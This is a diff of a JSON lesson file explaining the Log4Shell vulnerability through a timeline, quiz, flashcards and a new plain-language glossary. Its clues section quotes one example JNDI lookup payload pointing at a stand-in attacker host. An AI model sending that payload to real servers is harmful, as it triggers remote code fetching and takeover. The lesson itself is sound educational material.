@@ -11,12 +11,30 @@
     "In late November 2021 a security researcher at Alibaba Cloud, Chen Zhaojun, privately told the Apache team about a problem in Log4j 2. On 9 December it became public, and within days attackers around the world were trying it on everything they could reach."
   ],
   "timeline": [
-    { "t": "2013", "text": "The flaw enters Log4j 2 (from version 2.0-beta9). It will sit unnoticed for about eight years." },
-    { "t": "24 Nov 2021", "text": "Chen Zhaojun of Alibaba Cloud reports the problem privately to Apache." },
-    { "t": "6 Dec 2021", "text": "A first fixed release candidate, 2.15.0-rc1, appears." },
-    { "t": "9 Dec 2021", "text": "The flaw, CVE-2021-44228, goes public with a severity score of 10 out of 10." },
-    { "t": "Days after", "text": "Security firms report millions of attack attempts, at times over a hundred per minute. Defenders scramble to find every Java app that uses Log4j." },
-    { "t": "13 Dec 2021", "text": "Version 2.16.0 switches off the risky lookup features by default." }
+    {
+      "t": "2013",
+      "text": "The flaw enters Log4j 2 (from version 2.0-beta9). It will sit unnoticed for about eight years."
+    },
+    {
+      "t": "24 Nov 2021",
+      "text": "Chen Zhaojun of Alibaba Cloud reports the problem privately to Apache."
+    },
+    {
+      "t": "6 Dec 2021",
+      "text": "A first fixed release candidate, 2.15.0-rc1, appears."
+    },
+    {
+      "t": "9 Dec 2021",
+      "text": "The flaw, CVE-2021-44228, goes public with a severity score of 10 out of 10."
+    },
+    {
+      "t": "Days after",
+      "text": "Security firms report millions of attack attempts, at times over a hundred per minute. Defenders scramble to find every Java app that uses Log4j."
+    },
+    {
+      "t": "13 Dec 2021",
+      "text": "Version 2.16.0 switches off the risky lookup features by default."
+    }
   ],
   "clues": [
     "Attackers sent text such as `${jndi:ldap://evil.example/a}` into any field a server might log: usernames, search boxes, even the browser's User-Agent header.",
@@ -27,10 +45,26 @@
   ],
   "question": "How could logging a piece of text let attackers run code?",
   "options": [
-    { "text": "The text was so long it overflowed a buffer in the log file", "correct": false, "feedback": "The payload was short; the danger was what Log4j did with its meaning, not its length." },
-    { "text": "Attackers stole the servers' passwords and logged in", "correct": false, "feedback": "No password was needed; CISA notes an unauthenticated remote attacker could take control." },
-    { "text": "The log files were publicly readable, revealing secrets", "correct": false, "feedback": "Leaky logs are a real problem, but here the attack worked even if nobody could read the logs." },
-    { "text": "Log4j interpreted `${jndi:...}` inside the message and loaded Java code from the attacker's server", "correct": true, "feedback": "Right: a lookup feature turned logged data into an instruction to fetch and run remote code." }
+    {
+      "text": "The text was so long it overflowed a buffer in the log file",
+      "correct": false,
+      "feedback": "The payload was short; the danger was what Log4j did with its meaning, not its length."
+    },
+    {
+      "text": "Attackers stole the servers' passwords and logged in",
+      "correct": false,
+      "feedback": "No password was needed; CISA notes an unauthenticated remote attacker could take control."
+    },
+    {
+      "text": "The log files were publicly readable, revealing secrets",
+      "correct": false,
+      "feedback": "Leaky logs are a real problem, but here the attack worked even if nobody could read the logs."
+    },
+    {
+      "text": "Log4j interpreted `${jndi:...}` inside the message and loaded Java code from the attacker's server",
+      "correct": true,
+      "feedback": "Right: a lookup feature turned logged data into an instruction to fetch and run remote code."
+    }
   ],
   "reveal": [
     "Log4j 2 had a convenience feature: when it logged a message, it scanned for expressions like `${prefix:name}` and replaced them with values. That is handy for a developer writing `${env:USER}` in a log format. But Log4j also applied it to the content being logged, including text that came straight from users.",
@@ -46,18 +80,168 @@
   ],
   "impact": "Rated 10 out of 10 in severity; millions of attack attempts within days and months of patching across nearly every industry that runs Java.",
   "sources": [
-    { "title": "Apache Log4j security vulnerabilities (CVE-2021-44228)", "url": "https://logging.apache.org/log4j/2.x/security.html" },
-    { "title": "CISA: Apache Log4j vulnerability guidance", "url": "https://www.cisa.gov/news-events/news/apache-log4j-vulnerability-guidance" },
-    { "title": "Log4Shell, Wikipedia", "url": "https://en.wikipedia.org/wiki/Log4Shell" }
+    {
+      "title": "Apache Log4j security vulnerabilities (CVE-2021-44228)",
+      "url": "https://logging.apache.org/log4j/2.x/security.html"
+    },
+    {
+      "title": "CISA: Apache Log4j vulnerability guidance",
+      "url": "https://www.cisa.gov/news-events/news/apache-log4j-vulnerability-guidance"
+    },
+    {
+      "title": "Log4Shell, Wikipedia",
+      "url": "https://en.wikipedia.org/wiki/Log4Shell"
+    }
   ],
   "recall": [
-    { "q": "What made Log4Shell possible?", "options": ["A weak default password", "Log4j expanding `${...}` lookups inside logged user text", "An unencrypted network protocol", "A bug in the Java compiler"], "answer": 1, "why": "Logged data was interpreted as an instruction, including JNDI lookups to remote servers." },
-    { "q": "What did an attacker need to exploit a vulnerable server?", "options": ["Physical access to the machine", "An administrator account", "A way to get some text into anything the server logs", "A copy of the server's source code"], "answer": 2, "why": "Any logged field, like a username or a User-Agent header, was enough." },
-    { "q": "Which bug shares Log4Shell's root mistake?", "options": ["SQL injection", "A disk running out of space", "A slow network", "A typo in a config file"], "answer": 0, "why": "Both let user-supplied text be interpreted as commands instead of treated as plain data." }
+    {
+      "q": "What made Log4Shell possible?",
+      "options": [
+        "A weak default password",
+        "Log4j expanding `${...}` lookups inside logged user text",
+        "An unencrypted network protocol",
+        "A bug in the Java compiler"
+      ],
+      "answer": 1,
+      "why": "Logged data was interpreted as an instruction, including JNDI lookups to remote servers."
+    },
+    {
+      "q": "What did an attacker need to exploit a vulnerable server?",
+      "options": [
+        "Physical access to the machine",
+        "An administrator account",
+        "A way to get some text into anything the server logs",
+        "A copy of the server's source code"
+      ],
+      "answer": 2,
+      "why": "Any logged field, like a username or a User-Agent header, was enough."
+    },
+    {
+      "q": "Which bug shares Log4Shell's root mistake?",
+      "options": [
+        "SQL injection",
+        "A disk running out of space",
+        "A slow network",
+        "A typo in a config file"
+      ],
+      "answer": 0,
+      "why": "Both let user-supplied text be interpreted as commands instead of treated as plain data."
+    }
   ],
   "cards": [
-    { "front": "What is remote code execution (RCE)?", "back": "When an attacker can make a computer they do not control run their code over a network. It is usually the most severe class of vulnerability." },
-    { "front": "What is the core lesson of Log4Shell?", "back": "Never interpret untrusted data. Writing user text to a log should never trigger lookups, network calls or code." },
-    { "front": "Why was Log4Shell so hard to clean up?", "back": "Log4j was buried inside countless products and dependencies. Organisations first had to discover where they were even using it." }
+    {
+      "front": "What is remote code execution (RCE)?",
+      "back": "When an attacker can make a computer they do not control run their code over a network. It is usually the most severe class of vulnerability."
+    },
+    {
+      "front": "What is the core lesson of Log4Shell?",
+      "back": "Never interpret untrusted data. Writing user text to a log should never trigger lookups, network calls or code."
+    },
+    {
+      "front": "Why was Log4Shell so hard to clean up?",
+      "back": "Log4j was buried inside countless products and dependencies. Organisations first had to discover where they were even using it."
+    }
+  ],
+  "plain": "Almost every program keeps a diary of what happens, called a log, and a free tool called Log4j wrote those diaries for a huge number of Java programs. Logging seems harmless: it just writes down what users typed. In December 2021 the world learned that a single line of cleverly written text could let a stranger take over any server that logged it.",
+  "terms": [
+    {
+      "t": "log",
+      "d": "A running diary a program writes about what it is doing, such as 'user bob logged in'. Programs often log whatever users type.",
+      "also": [
+        "logs",
+        "logging",
+        "logged"
+      ]
+    },
+    {
+      "t": "Java",
+      "d": "A popular programming language used for business apps, websites and devices. Log4Shell affected Java programs that used Log4j 2."
+    },
+    {
+      "t": "Apache",
+      "d": "The Apache Software Foundation, a non-profit that looks after many free software projects, including Log4j."
+    },
+    {
+      "t": "Log4j",
+      "d": "A free, widely used Java library for writing logs. Version 2 had a feature that turned certain text into instructions.",
+      "also": [
+        "Log4j 2"
+      ]
+    },
+    {
+      "t": "library",
+      "d": "A ready-made bundle of code that programmers include in their own programs instead of writing it themselves."
+    },
+    {
+      "t": "dependencies",
+      "d": "Other pieces of software a program relies on, which can rely on others in turn. Log4j was often buried several layers deep, so nobody knew it was there."
+    },
+    {
+      "t": "CVE",
+      "d": "Common Vulnerabilities and Exposures: a public ID number given to each known security flaw. Log4Shell is CVE-2021-44228.",
+      "also": [
+        "CVE-2021-44228"
+      ]
+    },
+    {
+      "t": "User-Agent",
+      "d": "A line of text a web browser sends with every request to say what browser it is. Servers often log it, and attackers put their trick text in it."
+    },
+    {
+      "t": "JNDI",
+      "d": "Java Naming and Directory Interface: a Java feature for fetching an object from a directory service. Log4j would follow a JNDI instruction found inside a log message.",
+      "also": [
+        "jndi"
+      ]
+    },
+    {
+      "t": "LDAP",
+      "d": "A protocol for looking things up in a directory, like a phone book for networks. An attacker's LDAP server answered with a pointer to malicious Java code.",
+      "also": [
+        "ldap"
+      ]
+    },
+    {
+      "t": "lookup",
+      "d": "Log4j's habit of swapping a ${...} expression in a message for a value. Applied to text from users, it became the hole.",
+      "also": [
+        "lookups",
+        "lookup features"
+      ]
+    },
+    {
+      "t": "remote code execution",
+      "d": "When an attacker can make a distant computer run their own program. It is about the worst kind of security flaw."
+    },
+    {
+      "t": "web firewall",
+      "d": "A filter in front of websites that blocks requests that look like attacks. It can catch known patterns, but attackers can disguise text."
+    },
+    {
+      "t": "outbound",
+      "d": "Connections a server makes out to the internet. Log4Shell needed the server to phone the attacker, so blocking outbound traffic helped.",
+      "also": [
+        "outgoing"
+      ]
+    },
+    {
+      "t": "SQL injection",
+      "d": "A classic attack where text typed into a form is run as a database command. Like Log4Shell, it comes from treating data as code."
+    },
+    {
+      "t": "software bill of materials",
+      "d": "A list of every component inside a piece of software, like an ingredients label. It lets you find every copy of a library quickly."
+    },
+    {
+      "t": "vendor",
+      "d": "A company that sells you a product. Many vendor products had Log4j inside, and only the vendor could patch them.",
+      "also": [
+        "vendors"
+      ]
+    },
+    {
+      "t": "CISO",
+      "d": "Chief Information Security Officer, the senior executive responsible for a company's security."
+    }
   ]
 }
